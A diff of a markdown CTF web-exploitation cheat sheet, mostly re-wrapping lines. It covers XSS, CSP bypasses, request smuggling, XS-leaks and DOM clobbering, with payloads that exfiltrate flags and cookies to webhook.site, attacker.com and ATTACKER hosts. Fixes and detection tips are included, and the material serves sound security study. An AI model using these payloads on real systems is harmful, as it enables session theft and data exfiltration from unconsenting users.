@@ -7,36 +7,54 @@
   - [Cookie Exfiltration](#cookie-exfiltration)
   - [Filter Bypass](#filter-bypass)
   - [Hex/Unicode Bypass](#hexunicode-bypass)
-- [DOMPurify Bypass via Trusted Backend Routes](#dompurify-bypass-via-trusted-backend-routes)
-- [JavaScript String Replace Exploitation](#javascript-string-replace-exploitation)
+- [DOMPurify Bypass via Trusted Backend
+  Routes](#dompurify-bypass-via-trusted-backend-routes)
+- [JavaScript String Replace
+  Exploitation](#javascript-string-replace-exploitation)
 - [Client-Side Path Traversal (CSPT)](#client-side-path-traversal-cspt)
 - [Cache Poisoning](#cache-poisoning)
 - [Hidden DOM Elements](#hidden-dom-elements)
-- [React-Controlled Input Programmatic Filling](#react-controlled-input-programmatic-filling)
+- [React-Controlled Input Programmatic
+  Filling](#react-controlled-input-programmatic-filling)
 - [Magic Link + Redirect Chain XSS](#magic-link--redirect-chain-xss)
 - [Content-Type via File Extension](#content-type-via-file-extension)
-- [DOM XSS via jQuery Hashchange (Crypto-Cat)](#dom-xss-via-jquery-hashchange-crypto-cat)
+- [DOM XSS via jQuery Hashchange
+  (Crypto-Cat)](#dom-xss-via-jquery-hashchange-crypto-cat)
 - [Shadow DOM XSS](#shadow-dom-xss)
 - [DOM Clobbering + MIME Mismatch](#dom-clobbering--mime-mismatch)
-- [HTTP Request Smuggling via Cache Proxy](#http-request-smuggling-via-cache-proxy)
+- [HTTP Request Smuggling via Cache
+  Proxy](#http-request-smuggling-via-cache-proxy)
 - [CSS/JS Paywall Bypass](#cssjs-paywall-bypass)
 - [JPEG+HTML Polyglot XSS (EHAX 2026)](#jpeghtml-polyglot-xss-ehax-2026)
 - [JSFuck Decoding](#jsfuck-decoding)
-- [Admin Bot javascript: URL Scheme Bypass (DiceCTF 2026)](#admin-bot-javascript-url-scheme-bypass-dicectf-2026)
-- [XS-Leak via Image Load Timing + GraphQL CSRF (HTB GrandMonty)](#xs-leak-via-image-load-timing--graphql-csrf-htb-grandmonty)
+- [Admin Bot javascript: URL Scheme Bypass (DiceCTF
+  2026)](#admin-bot-javascript-url-scheme-bypass-dicectf-2026)
+- [XS-Leak via Image Load Timing + GraphQL CSRF (HTB
+  GrandMonty)](#xs-leak-via-image-load-timing--graphql-csrf-htb-grandmonty)
   - [Why it works](#why-it-works)
-  - [Step 1 — Redirect bot via meta refresh (CSP bypass)](#step-1--redirect-bot-via-meta-refresh-csp-bypass)
-  - [Step 2 — Timing oracle via image loads](#step-2--timing-oracle-via-image-loads)
-  - [Step 3 — Character-by-character extraction](#step-3--character-by-character-extraction)
+  - [Step 1 — Redirect bot via meta refresh (CSP
+    bypass)](#step-1--redirect-bot-via-meta-refresh-csp-bypass)
+  - [Step 2 — Timing oracle via image
+    loads](#step-2--timing-oracle-via-image-loads)
+  - [Step 3 — Character-by-character
+    extraction](#step-3--character-by-character-extraction)
   - [Step 4 — Host exploit and tunnel](#step-4--host-exploit-and-tunnel)
-- [Unicode Case Folding XSS Bypass (UNbreakable 2026)](#unicode-case-folding-xss-bypass-unbreakable-2026)
-- [CSS Font Glyph Width + Container Query Exfiltration (UNbreakable 2026)](#css-font-glyph-width--container-query-exfiltration-unbreakable-2026)
-- [Hyperscript CDN CSP Bypass (UNbreakable 2026)](#hyperscript-cdn-csp-bypass-unbreakable-2026)
-- [PBKDF2 Prefix Timing Oracle via postMessage (UNbreakable 2026)](#pbkdf2-prefix-timing-oracle-via-postmessage-unbreakable-2026)
-- [Client-Side HMAC Bypass via Leaked JS Secret (Codegate 2013)](#client-side-hmac-bypass-via-leaked-js-secret-codegate-2013)
-- [Terminal Control Character Obfuscation (SECCON 2015)](#terminal-control-character-obfuscation-seccon-2015)
-- [CSP Bypass via Cloud Function Whitelisted Domain (BSidesSF 2025)](#csp-bypass-via-cloud-function-whitelisted-domain-bsidessf-2025)
-- [CSP Nonce Bypass via base Tag Hijacking (BSidesSF 2026)](#csp-nonce-bypass-via-base-tag-hijacking-bsidessf-2026)
+- [Unicode Case Folding XSS Bypass (UNbreakable
+  2026)](#unicode-case-folding-xss-bypass-unbreakable-2026)
+- [CSS Font Glyph Width + Container Query Exfiltration (UNbreakable
+  2026)](#css-font-glyph-width--container-query-exfiltration-unbreakable-2026)
+- [Hyperscript CDN CSP Bypass (UNbreakable
+  2026)](#hyperscript-cdn-csp-bypass-unbreakable-2026)
+- [PBKDF2 Prefix Timing Oracle via postMessage (UNbreakable
+  2026)](#pbkdf2-prefix-timing-oracle-via-postmessage-unbreakable-2026)
+- [Client-Side HMAC Bypass via Leaked JS Secret (Codegate
+  2013)](#client-side-hmac-bypass-via-leaked-js-secret-codegate-2013)
+- [Terminal Control Character Obfuscation (SECCON
+  2015)](#terminal-control-character-obfuscation-seccon-2015)
+- [CSP Bypass via Cloud Function Whitelisted Domain (BSidesSF
+  2025)](#csp-bypass-via-cloud-function-whitelisted-domain-bsidessf-2025)
+- [CSP Nonce Bypass via base Tag Hijacking (BSidesSF
+  2026)](#csp-nonce-bypass-via-base-tag-hijacking-bsidessf-2026)
 
 ---
 
@@ -77,14 +95,16 @@
 
 ## DOMPurify Bypass via Trusted Backend Routes
 
-Frontend sanitizes before autosave, but backend trusts autosave — no sanitization.
+Frontend sanitizes before autosave, but backend trusts autosave — no
+sanitization.
 Exploit: POST directly to `/api/autosave` with XSS payload.
 
 ---
 
 ## JavaScript String Replace Exploitation
 
-`.replace()` special patterns: `$\`` = content BEFORE match,`$'` = content AFTER match
+`.replace()` special patterns: `$\`` = content BEFORE match,`$'` = content AFTER
+match
 Payload: `<img src="abc$\`<img src=x onerror=alert(1)>">`
 
 ---
@@ -98,9 +118,11 @@ const profileId = urlParams.get("id");
 fetch("/log/" + profileId, { method: "POST", body: JSON.stringify({...}) });
 ```
 
-Exploit: `/user/profile?id=../admin/addAdmin` → fetches `/admin/addAdmin` with CSRF body
+Exploit: `/user/profile?id=../admin/addAdmin` → fetches `/admin/addAdmin` with
+CSRF body
 
-Parameter pollution: `/user/profile?id=1&id=../admin/addAdmin` (backend uses first, frontend uses last)
+Parameter pollution: `/user/profile?id=1&id=../admin/addAdmin` (backend uses
+first, frontend uses last)
 
 ---
 
@@ -117,7 +139,8 @@ requests.get(f"{TARGET}/search?query=harmless", data=f"query=<script>evil()</scr
 
 ## Hidden DOM Elements
 
-Proof/flag in `display: none`, `visibility: hidden`, `opacity: 0`, or off-screen elements:
+Proof/flag in `display: none`, `visibility: hidden`, `opacity: 0`, or off-screen
+elements:
 
 ```javascript
 document.querySelectorAll('[style*="display: none"], [hidden]')
@@ -147,7 +170,8 @@ input.dispatchEvent(new Event('input', { bubbles: true }));
 input.dispatchEvent(new Event('change', { bubbles: true }));
 ```
 
-Works for React, Vue, Angular. Essential for automated form filling via DevTools.
+Works for React, Vue, Angular. Essential for automated form filling via
+DevTools.
 
 ---
 
@@ -172,7 +196,9 @@ noteId = '<img src=x onerror="alert(1)">.html'
 
 ## DOM XSS via jQuery Hashchange (Crypto-Cat)
 
-**Pattern:** jQuery's `$()` selector sink combined with `location.hash` source and `hashchange` event handler. Modern jQuery patches block direct `$(location.hash)` HTML injection, but iframe-triggered hashchange bypasses it.
+**Pattern:** jQuery's `$()` selector sink combined with `location.hash` source
+and `hashchange` event handler. Modern jQuery patches block direct
+`$(location.hash)` HTML injection, but iframe-triggered hashchange bypasses it.
 
 **Vulnerable pattern:**
 
@@ -183,7 +209,8 @@ $(window).on('hashchange', function() {
 });
 ```
 
-**Exploit via iframe:** Trigger hashchange without direct user interaction by loading the target in an iframe, then modifying the hash via `onload`:
+**Exploit via iframe:** Trigger hashchange without direct user interaction by
+loading the target in an iframe, then modifying the hash via `onload`:
 
 ```html
 <iframe src="https://vulnerable.com/#"
@@ -191,15 +218,20 @@ $(window).on('hashchange', function() {
 </iframe>
 ```
 
-**Key insight:** The iframe's `onload` fires after the initial load, then changing `this.src` triggers a `hashchange` event in the target page. The hash content (`<img src=x onerror=print()>`) passes through jQuery's `$()` which interprets it as HTML, creating a DOM element with the XSS payload.
+**Key insight:** The iframe's `onload` fires after the initial load, then
+changing `this.src` triggers a `hashchange` event in the target page. The hash
+content (`<img src=x onerror=print()>`) passes through jQuery's `$()` which
+interprets it as HTML, creating a DOM element with the XSS payload.
 
-**Detection:** Look for `$(location.hash)`, `$(window.location.hash)`, or any jQuery selector that accepts user-controlled input from URL fragments.
+**Detection:** Look for `$(location.hash)`, `$(window.location.hash)`, or any
+jQuery selector that accepts user-controlled input from URL fragments.
 
 ---
 
 ## Shadow DOM XSS
 
-**Closed Shadow DOM exfiltration (Pragyan 2026):** Wrap `attachShadow` in a Proxy to capture shadow root references:
+**Closed Shadow DOM exfiltration (Pragyan 2026):** Wrap `attachShadow` in a
+Proxy to capture shadow root references:
 
 ```javascript
 var _r, _o = Element.prototype.attachShadow;
@@ -209,21 +241,27 @@ Element.prototype.attachShadow = new Proxy(_o, {
 // After target script creates shadow DOM, _r contains the root
 ```
 
-**Indirect eval scope escape:** `(0,eval)('code')` escapes `with(document)` scope restrictions.
+**Indirect eval scope escape:** `(0,eval)('code')` escapes `with(document)`
+scope restrictions.
 
-**Payload smuggling via avatar URL:** Encode full JS payload in avatar URL after fixed prefix, extract with `avatar.slice(N)`:
+**Payload smuggling via avatar URL:** Encode full JS payload in avatar URL after
+fixed prefix, extract with `avatar.slice(N)`:
 
 ```html
 <svg/onload=(0,eval)('eval(avatar.slice(24))')>
 ```
 
-**`</script>` injection (Shadow Fight 2):** Keyword filters often miss HTML structural tags. `</script>` closes existing script context, `<script src=//evil>` loads external script. External script reads flag from `document.scripts[].textContent`.
+**`</script>` injection (Shadow Fight 2):** Keyword filters often miss HTML
+structural tags. `</script>` closes existing script context, `<script
+src=//evil>` loads external script. External script reads flag from
+`document.scripts[].textContent`.
 
 ---
 
 ## DOM Clobbering + MIME Mismatch
 
-**MIME type confusion (Pragyan 2026):** CDN/server checks for `.jpeg` but not `.jpg` → serves `.jpg` as `text/html` → HTML in JPEG polyglot executes as page.
+**MIME type confusion (Pragyan 2026):** CDN/server checks for `.jpeg` but not
+`.jpg` → serves `.jpg` as `text/html` → HTML in JPEG polyglot executes as page.
 
 **Form-based DOM clobbering:**
 
@@ -236,12 +274,15 @@ Element.prototype.attachShadow = new Proxy(_o, {
 
 ## HTTP Request Smuggling via Cache Proxy
 
-**Cache proxy desync (Pragyan 2026):** When a caching TCP proxy returns cached responses without consuming request bodies, leftover bytes are parsed as the next request.
+**Cache proxy desync (Pragyan 2026):** When a caching TCP proxy returns cached
+responses without consuming request bodies, leftover bytes are parsed as the
+next request.
 
 **Cookie theft pattern:**
 
 1. Create cached resource (e.g., blog post)
-2. Send request with cached URL + appended incomplete POST (large Content-Length, partial body)
+2. Send request with cached URL + appended incomplete POST (large
+   Content-Length, partial body)
 3. Cache proxy returns cached response, doesn't consume POST body
 4. Admin bot's next request bytes fill the POST body → stored on server
 5. Read stored request to extract admin's cookies
@@ -266,9 +307,12 @@ outer_req = (
 
 ## CSS/JS Paywall Bypass
 
-**Pattern (Great Paywall, MetaCTF 2026):** Article content is fully present in the HTML but hidden behind a CSS/JS overlay (`position: fixed; z-index: 99999; backdrop-filter: blur(...)` with a "Subscribe" CTA).
+**Pattern (Great Paywall, MetaCTF 2026):** Article content is fully present in
+the HTML but hidden behind a CSS/JS overlay (`position: fixed; z-index: 99999;
+backdrop-filter: blur(...)` with a "Subscribe" CTA).
 
-**Quick solve:** `curl` the page — no CSS/JS rendering means the full article (and flag) are in the raw HTML.
+**Quick solve:** `curl` the page — no CSS/JS rendering means the full article
+(and flag) are in the raw HTML.
 
 ```bash
 curl -s https://target/article | grep -i "flag\|CTF{"
@@ -282,17 +326,23 @@ curl -s https://target/article | grep -i "flag\|CTF{"
 - `document.querySelector('#paywall-overlay').remove()` in console
 - Googlebot user-agent: `curl -H "User-Agent: Googlebot" https://target/article`
 
-**Key insight:** Many paywalls are client-side DOM overlays — the content is always in the HTML. The leetspeak hint "paywalls are just DOM" confirms this. Always try `curl` or view-source first before more complex approaches.
+**Key insight:** Many paywalls are client-side DOM overlays — the content is
+always in the HTML. The leetspeak hint "paywalls are just DOM" confirms this.
+Always try `curl` or view-source first before more complex approaches.
 
-**Detection:** Look for `<div>` elements with `position: fixed`, high `z-index`, and `backdrop-filter: blur()` in the page source — these are overlay-based paywalls.
+**Detection:** Look for `<div>` elements with `position: fixed`, high `z-index`,
+and `backdrop-filter: blur()` in the page source — these are overlay-based
+paywalls.
 
 ---
 
 ## JPEG+HTML Polyglot XSS (EHAX 2026)
 
-**Pattern (Metadata Meyham):** File upload accepts JPEG, serves uploaded files with permissive MIME type. Admin bot visits reported files.
+**Pattern (Metadata Meyham):** File upload accepts JPEG, serves uploaded files
+with permissive MIME type. Admin bot visits reported files.
 
-**Attack:** Create a JPEG+HTML polyglot — valid JPEG header followed by HTML/JS payload:
+**Attack:** Create a JPEG+HTML polyglot — valid JPEG header followed by HTML/JS
+payload:
 
 ```python
 from PIL import Image
@@ -340,17 +390,23 @@ while True:
 
 **Exfiltration methods (ranked by reliability):**
 
-1. **Self-upload:** Fetch `/admin`, upload result as filename → check `/files` for new uploads
-2. **Webhook:** `fetch('https://webhook.site/ID?flag='+data)` — may be blocked by CSP
-3. **DNS exfil:** `new Image().src = 'http://'+btoa(flag)+'.attacker.com'` — bypasses most CSP
+1. **Self-upload:** Fetch `/admin`, upload result as filename → check `/files`
+   for new uploads
+2. **Webhook:** `fetch('https://webhook.site/ID?flag='+data)` — may be blocked
+   by CSP
+3. **DNS exfil:** `new Image().src = 'http://'+btoa(flag)+'.attacker.com'` —
+   bypasses most CSP
 
-**Key insight:** JPEG files are tolerant of trailing data. Browsers parse HTML from anywhere in the response when MIME allows it. The polyglot is simultaneously a valid JPEG and valid HTML.
+**Key insight:** JPEG files are tolerant of trailing data. Browsers parse HTML
+from anywhere in the response when MIME allows it. The polyglot is
+simultaneously a valid JPEG and valid HTML.
 
 ---
 
 ## JSFuck Decoding
 
-**Pattern (JShit, PascalCTF 2026):** Page source contains JSFuck (`[]()!+` only). Decode by removing trailing `()()` and calling `.toString()` in Node.js:
+**Pattern (JShit, PascalCTF 2026):** Page source contains JSFuck (`[]()!+`
+only). Decode by removing trailing `()()` and calling `.toString()` in Node.js:
 
 ```javascript
 const code = fs.readFileSync('jsfuck.js', 'utf8');
@@ -363,7 +419,10 @@ console.log(func.toString());  // Reveals original code with hardcoded flag
 
 ## Admin Bot javascript: URL Scheme Bypass (DiceCTF 2026)
 
-**Pattern (Mirror Temple):** Admin bot navigates to user-supplied URL, validates with `new URL()` which only checks syntax — not protocol scheme. `javascript:` URLs pass validation and execute arbitrary JS in the bot's authenticated context.
+**Pattern (Mirror Temple):** Admin bot navigates to user-supplied URL, validates
+with `new URL()` which only checks syntax — not protocol scheme. `javascript:`
+URLs pass validation and execute arbitrary JS in the bot's authenticated
+context.
 
 **Vulnerable validation:**
 
@@ -392,7 +451,11 @@ curl -X POST 'https://target/report' \
   --data-urlencode "url=javascript:fetch('/flag').then(r=>r.text()).then(f=>location='https://webhook.site/ID/?flag='+encodeURIComponent(f))"
 ```
 
-**Why CSP/SRI don't help (B-Side variant):** The B-Side adds inlined CSS, SRI integrity hashes on scripts, and strict CSP. None of these matter because `javascript:` URLs execute in a **navigation context** — the bot navigates to the JS URL directly, not injecting into an existing page. The CSP of the target page is irrelevant since the JS runs before any page loads.
+**Why CSP/SRI don't help (B-Side variant):** The B-Side adds inlined CSS, SRI
+integrity hashes on scripts, and strict CSP. None of these matter because
+`javascript:` URLs execute in a **navigation context** — the bot navigates to
+the JS URL directly, not injecting into an existing page. The CSP of the target
+page is irrelevant since the JS runs before any page loads.
 
 **Fix:**
 
@@ -403,19 +466,29 @@ if (!['http:', 'https:'].includes(u.protocol)) {
 }
 ```
 
-**Key insight:** `new URL()` is a **syntax** validator, not a **security** validator. It accepts `javascript:`, `data:`, `file:`, `blob:`, and other dangerous schemes. Any admin bot or SSRF handler using `new URL()` alone for validation is vulnerable. Always allowlist protocols explicitly.
+**Key insight:** `new URL()` is a **syntax** validator, not a **security**
+validator. It accepts `javascript:`, `data:`, `file:`, `blob:`, and other
+dangerous schemes. Any admin bot or SSRF handler using `new URL()` alone for
+validation is vulnerable. Always allowlist protocols explicitly.
 
 ---
 
 ## XS-Leak via Image Load Timing + GraphQL CSRF (HTB GrandMonty)
 
-**Pattern:** Admin bot visits attacker page → JavaScript makes cross-origin requests to `localhost` GraphQL endpoint → measures time-based SQLi via image load timing → exfiltrates data character by character.
+**Pattern:** Admin bot visits attacker page → JavaScript makes cross-origin
+requests to `localhost` GraphQL endpoint → measures time-based SQLi via image
+load timing → exfiltrates data character by character.
 
 ### Why it works
 
-1. **GraphQL GET CSRF:** Many GraphQL implementations accept GET requests (not just POST+JSON). GET requests with images bypass CORS preflight — no `OPTIONS` check needed.
-2. **Bot runs on localhost:** The admin bot's browser can reach `localhost:1337/graphql` which is restricted from external access.
-3. **Image error timing:** `new Image().src = url` fires `onerror` after the server responds. If SQL `SLEEP(1)` executes, the response is slow → timing difference reveals whether a character matches.
+1. **GraphQL GET CSRF:** Many GraphQL implementations accept GET requests (not
+   just POST+JSON). GET requests with images bypass CORS preflight — no
+   `OPTIONS` check needed.
+2. **Bot runs on localhost:** The admin bot's browser can reach
+   `localhost:1337/graphql` which is restricted from external access.
+3. **Image error timing:** `new Image().src = url` fires `onerror` after the
+   server responds. If SQL `SLEEP(1)` executes, the response is slow → timing
+   difference reveals whether a character matches.
 
 ### Step 1 — Redirect bot via meta refresh (CSP bypass)
 
@@ -427,7 +500,8 @@ curl -b cookies.txt "http://TARGET/api/chat/send" \
   -d '{"message": "<meta http-equiv=\"refresh\" content=\"0;url=https://ATTACKER/exploit.html\" />"}'
 ```
 
-The bot navigates to the attacker page, where JavaScript executes freely (different origin, no CSP restriction).
+The bot navigates to the attacker page, where JavaScript executes freely
+(different origin, no CSP restriction).
 
 ### Step 2 — Timing oracle via image loads
 
@@ -484,15 +558,22 @@ cloudflared tunnel --url http://localhost:8888
 python3 -m http.server 8888
 ```
 
-**Key insight:** GraphQL GET requests bypass CORS preflight entirely — `new Image().src` triggers a simple GET that doesn't need `OPTIONS`. Combined with timing-based SQLi (`SLEEP()`), image `onerror` timing becomes a boolean oracle. The bot's localhost access turns a localhost-only SQLi into a remotely exploitable vulnerability.
+**Key insight:** GraphQL GET requests bypass CORS preflight entirely — `new
+Image().src` triggers a simple GET that doesn't need `OPTIONS`. Combined with
+timing-based SQLi (`SLEEP()`), image `onerror` timing becomes a boolean oracle.
+The bot's localhost access turns a localhost-only SQLi into a remotely
+exploitable vulnerability.
 
-**Detection:** Chat/message features with HTML injection + admin bot + GraphQL endpoint with SQL injection + localhost-only restrictions.
+**Detection:** Chat/message features with HTML injection + admin bot + GraphQL
+endpoint with SQL injection + localhost-only restrictions.
 
 ---
 
 ## Unicode Case Folding XSS Bypass (UNbreakable 2026)
 
-**Pattern (demolition):** Server-side sanitizer (Flask regex `<\s*/?\s*script`) only matches ASCII. A second processing layer (Go `strings.EqualFold`) applies Unicode case folding, which canonicalizes `ſ` (U+017F, Latin Long S) to `s`.
+**Pattern (demolition):** Server-side sanitizer (Flask regex `<\s*/?\s*script`)
+only matches ASCII. A second processing layer (Go `strings.EqualFold`) applies
+Unicode case folding, which canonicalizes `ſ` (U+017F, Latin Long S) to `s`.
 
 **Payload:**
 
@@ -502,8 +583,10 @@ python3 -m http.server 8888
 
 **How it works:**
 
-1. Flask regex checks for `<script` — `<ſcript` does not match (ſ ≠ s in ASCII regex)
-2. Go's `strings.EqualFold` canonicalizes `ſ` → `s`, treating `<ſcript>` as `<script>`
+1. Flask regex checks for `<script` — `<ſcript` does not match (ſ ≠ s in ASCII
+   regex)
+2. Go's `strings.EqualFold` canonicalizes `ſ` → `s`, treating `<ſcript>` as
+   `<script>`
 3. Frontend inserts via `innerHTML` — browser parses the now-valid script tag
 
 **Other Unicode folding pairs for bypass:**
@@ -513,34 +596,47 @@ python3 -m http.server 8888
 - `ﬁ` (U+FB01) → `fi`
 - `K` (U+212A, Kelvin sign) → `k` / `K`
 
-**Key insight:** Different layers applying different normalization standards (ASCII-only regex vs. Unicode-aware case folding) create bypass opportunities. Check what processing each layer applies.
+**Key insight:** Different layers applying different normalization standards
+(ASCII-only regex vs. Unicode-aware case folding) create bypass opportunities.
+Check what processing each layer applies.
 
 ---
 
 ## CSS Font Glyph Width + Container Query Exfiltration (UNbreakable 2026)
 
-**Pattern (larpin):** Exfiltrate inline script content (e.g., `window.__USER_CONFIG__`) via CSS injection without JavaScript execution. Uses custom font glyph widths and CSS container queries as an oracle.
+**Pattern (larpin):** Exfiltrate inline script content (e.g.,
+`window.__USER_CONFIG__`) via CSS injection without JavaScript execution. Uses
+custom font glyph widths and CSS container queries as an oracle.
 
 **Technique:**
 
-1. **Target selection** — CSS selector targets inline script: `script:not([src]):has(+script[src*='purify'])`
-2. **Custom font** — Each character glyph has a unique advance width: `width = (char_index + 1) * 1536` font units
-3. **Container query oracle** — Wrapping element uses `container-type: inline-size`. Container queries match specific width ranges to trigger background-image requests:
+1. **Target selection** — CSS selector targets inline script:
+   `script:not([src]):has(+script[src*='purify'])`
+2. **Custom font** — Each character glyph has a unique advance width: `width =
+   (char_index + 1) * 1536` font units
+3. **Container query oracle** — Wrapping element uses `container-type:
+   inline-size`. Container queries match specific width ranges to trigger
+   background-image requests:
 
 ```css
 @container (min-width: 150px) and (max-width: 160px) {
   .probe { background: url('https://attacker.com/?char=a&pos=0'); }
 }
 ```
-1. **Per-character probing** — Iterate positions, each probe narrows to one character based on measured width
+1. **Per-character probing** — Iterate positions, each probe narrows to one
+   character based on measured width
 
-**Key insight:** CSS container queries (no JavaScript needed) combined with custom font metrics create a pixel-perfect oracle for text content. Works even under strict CSP that blocks all scripts.
+**Key insight:** CSS container queries (no JavaScript needed) combined with
+custom font metrics create a pixel-perfect oracle for text content. Works even
+under strict CSP that blocks all scripts.
 
 ---
 
 ## Hyperscript CDN CSP Bypass (UNbreakable 2026)
 
-**Pattern (minegamble):** CSP allows `cdnjs.cloudflare.com` scripts. Hyperscript (`_hyperscript`) processes `_=` attributes client-side after HTML sanitization, enabling post-sanitization code execution.
+**Pattern (minegamble):** CSP allows `cdnjs.cloudflare.com` scripts. Hyperscript
+(`_hyperscript`) processes `_=` attributes client-side after HTML sanitization,
+enabling post-sanitization code execution.
 
 **Payload:**
 
@@ -553,16 +649,23 @@ python3 -m http.server 8888
 
 1. HTML passes sanitizer (no inline script, no event handlers)
 2. Hyperscript library loads from CDN (allowed by CSP)
-3. Hyperscript scans DOM for `_=` attributes and executes them as behavioral directives
-4. `on load` triggers arbitrary actions including fetch, DOM manipulation, cookie access
+3. Hyperscript scans DOM for `_=` attributes and executes them as behavioral
+   directives
+4. `on load` triggers arbitrary actions including fetch, DOM manipulation,
+   cookie access
 
-**Key insight:** Hyperscript, Alpine.js (`x-data`, `x-init`), htmx (`hx-get`, `hx-trigger`), and similar declarative JS frameworks execute code from HTML attributes that sanitizers don't recognize. If any CDN-hosted behavioral framework is CSP-allowed, it bypasses both CSP and HTML sanitizers.
+**Key insight:** Hyperscript, Alpine.js (`x-data`, `x-init`), htmx (`hx-get`,
+`hx-trigger`), and similar declarative JS frameworks execute code from HTML
+attributes that sanitizers don't recognize. If any CDN-hosted behavioral
+framework is CSP-allowed, it bypasses both CSP and HTML sanitizers.
 
 ---
 
 ## PBKDF2 Prefix Timing Oracle via postMessage (UNbreakable 2026)
 
-**Pattern (svfgp):** Server checks `secret.startsWith(candidate)` where verification involves expensive PBKDF2 (3M iterations). Mismatches return fast; matches run the full KDF, creating a measurable timing difference.
+**Pattern (svfgp):** Server checks `secret.startsWith(candidate)` where
+verification involves expensive PBKDF2 (3M iterations). Mismatches return fast;
+matches run the full KDF, creating a measurable timing difference.
 
 **Exfiltration via postMessage:**
 
@@ -585,19 +688,25 @@ async function probeChar(known, candidates) {
 }
 ```
 
-**Key insight:** Any expensive server-side operation (PBKDF2, bcrypt, Argon2) guarded by a short-circuit prefix check creates a timing oracle. The `startsWith` fast-fail vs. full-KDF timing difference is measurable cross-origin via popup navigation timing.
+**Key insight:** Any expensive server-side operation (PBKDF2, bcrypt, Argon2)
+guarded by a short-circuit prefix check creates a timing oracle. The
+`startsWith` fast-fail vs. full-KDF timing difference is measurable cross-origin
+via popup navigation timing.
 
 ---
 
 ## Client-Side HMAC Bypass via Leaked JS Secret (Codegate 2013)
 
-**Pattern:** Application builds request URLs client-side with an HMAC parameter. The secret key is hardcoded in obfuscated JavaScript.
+**Pattern:** Application builds request URLs client-side with an HMAC parameter.
+The secret key is hardcoded in obfuscated JavaScript.
 
 **Attack steps:**
 
-1. Deobfuscate client-side JS (jsbeautifier.org or browser DevTools pretty-print)
+1. Deobfuscate client-side JS (jsbeautifier.org or browser DevTools
+   pretty-print)
 2. Locate the signing function and extract the hardcoded secret
-3. Use the leaked function directly in browser console to forge valid signatures for arbitrary requests
+3. Use the leaked function directly in browser console to forge valid signatures
+   for arbitrary requests
 
 ```javascript
 // Discovered in deobfuscated main.js:
@@ -611,13 +720,18 @@ var forgedUrl = "/load?p=index.php&s=" + calcSHA1("index.php" + "Ace in the Hole
 // Fetching index.php via the p parameter returns raw PHP source code
 ```
 
-**Key insight:** Client-side HMAC/signature schemes leak the secret by definition — the signing key must be present in the JavaScript. Deobfuscate the JS, extract the secret, then forge signatures for any parameter value. Check for global functions like `calcSHA1`, `hmac`, `sign` in the browser console.
+**Key insight:** Client-side HMAC/signature schemes leak the secret by
+definition — the signing key must be present in the JavaScript. Deobfuscate the
+JS, extract the secret, then forge signatures for any parameter value. Check for
+global functions like `calcSHA1`, `hmac`, `sign` in the browser console.
 
 ---
 
 ## Terminal Control Character Obfuscation (SECCON 2015)
 
-Server responses may hide data using ASCII backspace (0x08) characters. The terminal renders `S\x08` as a space (overwrites 'S'), making the flag invisible in normal display. Extract by reading raw bytes:
+Server responses may hide data using ASCII backspace (0x08) characters. The
+terminal renders `S\x08` as a space (overwrites 'S'), making the flag invisible
+in normal display. Extract by reading raw bytes:
 
 ```python
 import socket
@@ -632,10 +746,12 @@ flag = data.replace(b'\x08', b'').replace(b' ', b'')
 
 ## CSP Bypass via Cloud Function Whitelisted Domain (BSidesSF 2025)
 
-When Content-Security-Policy whitelists cloud platform domains (e.g., `*.us-central1.run.app`, `*.cloudfunctions.net`, `*.azurewebsites.net`):
+When Content-Security-Policy whitelists cloud platform domains (e.g.,
+`*.us-central1.run.app`, `*.cloudfunctions.net`, `*.azurewebsites.net`):
 
 1. Deploy a malicious script to the whitelisted cloud platform
-2. Load it via `<script src="https://your-func-xxxxx.us-central1.run.app">` — passes CSP
+2. Load it via `<script src="https://your-func-xxxxx.us-central1.run.app">` —
+   passes CSP
 3. Exfiltrate data from the vulnerable page
 
 ```python
@@ -653,15 +769,22 @@ def serveIt(request):
                        'Access-Control-Allow-Origin': '*'})
 ```
 
-Deploy with `gcloud functions deploy serveIt --runtime python39 --trigger-http --allow-unauthenticated`.
+Deploy with `gcloud functions deploy serveIt --runtime python39 --trigger-http
+--allow-unauthenticated`.
 
-**Key insight:** Cloud platform domains are shared infrastructure. Whitelisting `*.run.app` or `*.cloudfunctions.net` in CSP allows any attacker-deployed function to serve scripts. Prefer `nonce-based` or `hash-based` CSP over domain whitelists for cloud-hosted applications.
+**Key insight:** Cloud platform domains are shared infrastructure. Whitelisting
+`*.run.app` or `*.cloudfunctions.net` in CSP allows any attacker-deployed
+function to serve scripts. Prefer `nonce-based` or `hash-based` CSP over domain
+whitelists for cloud-hosted applications.
 
 ---
 
 ## CSP Nonce Bypass via base Tag Hijacking (BSidesSF 2026)
 
-**Pattern (web-tutorial-2):** CSP uses `script-src 'nonce-xxx'` to restrict script execution to nonced scripts. However, the CSP is missing the `base-uri` directive. If you can inject HTML before a nonced script that loads from a relative URL, inject a `<base>` tag to redirect the relative URL to your server.
+**Pattern (web-tutorial-2):** CSP uses `script-src 'nonce-xxx'` to restrict
+script execution to nonced scripts. However, the CSP is missing the `base-uri`
+directive. If you can inject HTML before a nonced script that loads from a
+relative URL, inject a `<base>` tag to redirect the relative URL to your server.
 
 **Vulnerable CSP:**
 
@@ -682,8 +805,10 @@ Notice: no `base-uri` directive.
 
 **How it works:**
 
-1. The `<base href="https://attacker.com/">` tag changes the base URL for all relative URLs on the page
-2. When the browser encounters `<script nonce="abc123" src="test.js">`, it resolves `test.js` relative to the new base → `https://attacker.com/test.js`
+1. The `<base href="https://attacker.com/">` tag changes the base URL for all
+   relative URLs on the page
+2. When the browser encounters `<script nonce="abc123" src="test.js">`, it
+   resolves `test.js` relative to the new base → `https://attacker.com/test.js`
 3. The script has a valid nonce, so CSP allows it
 4. The script loads from the attacker's server, executing arbitrary JavaScript
 
@@ -705,10 +830,19 @@ fetch('/api/flag')
 <base href="https://attacker.com/">
 ```
 
-**Key insight:** The `<base>` tag affects ALL relative URLs on the page, including nonced scripts. CSP `script-src 'nonce-xxx'` only validates that the nonce matches — it does NOT restrict where the script is loaded from (that would require `script-src` with domain restrictions). Without `base-uri 'self'` or `base-uri 'none'` in the CSP, any HTML injection point before a relative-URL nonced script enables full CSP bypass.
+**Key insight:** The `<base>` tag affects ALL relative URLs on the page,
+including nonced scripts. CSP `script-src 'nonce-xxx'` only validates that the
+nonce matches — it does NOT restrict where the script is loaded from (that would
+require `script-src` with domain restrictions). Without `base-uri 'self'` or
+`base-uri 'none'` in the CSP, any HTML injection point before a relative-URL
+nonced script enables full CSP bypass.
 
-**Defense:** Always include `base-uri 'self'` or `base-uri 'none'` in CSP policies that use nonces. This prevents `<base>` tag injection from redirecting script sources.
